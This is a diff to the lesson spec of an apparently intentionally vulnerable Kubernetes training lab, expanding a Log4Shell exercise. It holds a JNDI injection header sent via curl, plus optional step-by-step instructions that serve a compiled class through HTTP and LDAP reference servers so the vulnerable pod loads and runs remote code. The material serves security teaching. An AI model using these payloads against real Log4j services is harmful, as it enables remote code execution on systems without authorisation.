@@ -33,14 +33,35 @@ export const kubernetesLessons: KubernetesLessonSpec[] = [
       evidence:
         'Use the cluster callback listener at lesson.default.svc.cluster.local:1389 with the unsafe service, then use Explore to compare the compromised workload’s security context with the restricted candidate.',
       instructions: `<ol>
-        <li><p>The unsafe service logs the <code>X-API-Version</code> header. Use the cluster callback listener at <code>lesson.default.svc.cluster.local:1389</code>.</p>
+        <li><p>Send the lookup. The unsafe service logs the <code>X-API-Version</code> header with a vulnerable Log4j, so it connects to the callback listener at <code>lesson.default.svc.cluster.local:1389</code>.</p>
           <pre><code>curl -sS \\
   -H 'X-API-Version: \${jndi:ldap://lesson.default.svc.cluster.local:1389/k01}' \\
   http://madgoat.tech/api/goat4shell-unsafe/goatShell</code></pre>
-          <p>The unsafe service endpoint is <code>madgoat.tech</code> on port <code>80</code>. After the request, use Explore and check <code>observations.log4shellListener.callbackObserved</code>. A value of <code>true</code> shows that attacker-controlled input reached the vulnerable Log4j process.</p></li>
-        <li><p>In the shell from that exercise, inspect the compromised process without changing the cluster.</p>
-          <pre><code>id
-grep -E 'Cap(Prm|Eff)' /proc/1/status</code></pre>
+          <p>The request can take about 20 seconds. Use Explore and check <code>observations.log4shellListener.callbackObserved</code>. A value of <code>true</code> shows that the unsafe pod reached the listener. The listener only records the connection. It does not return a payload, and this trigger does not give you a shell.</p></li>
+        <li><p><strong>Optional, lab only: serve a JNDI reference.</strong> To make the lookup load a class, run a reference server yourself. The lab does not start one. The files are in <code>scripts/jndi-lab/</code> in the deployment repository.</p>
+          <ol>
+            <li><p>Compile the benign payload. It runs <code>id</code> and writes the output to <code>/tmp/k01-jndi-proof.txt</code> in the container. Do not commit the <code>.class</code> files.</p>
+              <pre><code>cd scripts/jndi-lab
+docker run --rm -v "$PWD":/w -w /w eclipse-temurin:17-jdk javac Exec.java</code></pre></li>
+            <li><p>Serve the class over HTTP from the same folder. Bind to an address that the Minikube pods can reach.</p>
+              <pre><code>python3 -m http.server 8000 --bind &lt;host-ip-reachable-from-minikube&gt;</code></pre></li>
+            <li><p>Start the LDAP reference server and point its codebase at the HTTP server.</p>
+              <pre><code>python3 ldap_reference_server.py --listen 0.0.0.0:1390 \\
+  --codebase http://&lt;host-ip-reachable-from-minikube&gt;:8000/ --factory Exec</code></pre></li>
+            <li><p>Allow remote class loading in the unsafe pod. JDK 17 blocks remote codebases by default, so set this environment variable on the <code>mad4shell-unsafe</code> workload and redeploy it.</p>
+              <pre><code>JAVA_TOOL_OPTIONS=-Dcom.sun.jndi.ldap.object.trustURLCodebase=true</code></pre></li>
+            <li><p>Send the lookup to the reference server instead of the lesson listener.</p>
+              <pre><code>curl -sS \\
+  -H 'X-API-Version: \${jndi:ldap://&lt;host-ip-reachable-from-minikube&gt;:1390/k01}' \\
+  http://madgoat.tech/api/goat4shell-unsafe/goatShell</code></pre></li>
+            <li><p>Read the marker from the pod. This does not open a shell.</p>
+              <pre><code>kubectl exec deployment/mad4shell-unsafe -- cat /tmp/k01-jndi-proof.txt</code></pre></li>
+            <li><p>Clean up. Stop both servers, remove the environment variable, and run <code>kubectl exec deployment/mad4shell-unsafe -- rm -f /tmp/k01-jndi-proof.txt</code>.</p></li>
+          </ol>
+          <p>Keep ports 8000 and 1390 closed to anything outside the lab network.</p></li>
+        <li><p>Run the privilege checks in the unsafe pod. The trigger does not give you a shell, so use <code>kubectl exec</code> from your lab terminal.</p>
+          <pre><code>kubectl exec deployment/mad4shell-unsafe -- id
+kubectl exec deployment/mad4shell-unsafe -- grep -E 'Cap(Prm|Eff)' /proc/1/status</code></pre>
           <p>The unsafe pod runs as UID <code>0</code>. Its effective capabilities reflect the privileged container boundary.</p></li>
         <li><p>Use Explore or the Deployment manifest to confirm <code>securityContext.privileged: true</code>.</p></li>
       </ol>`,
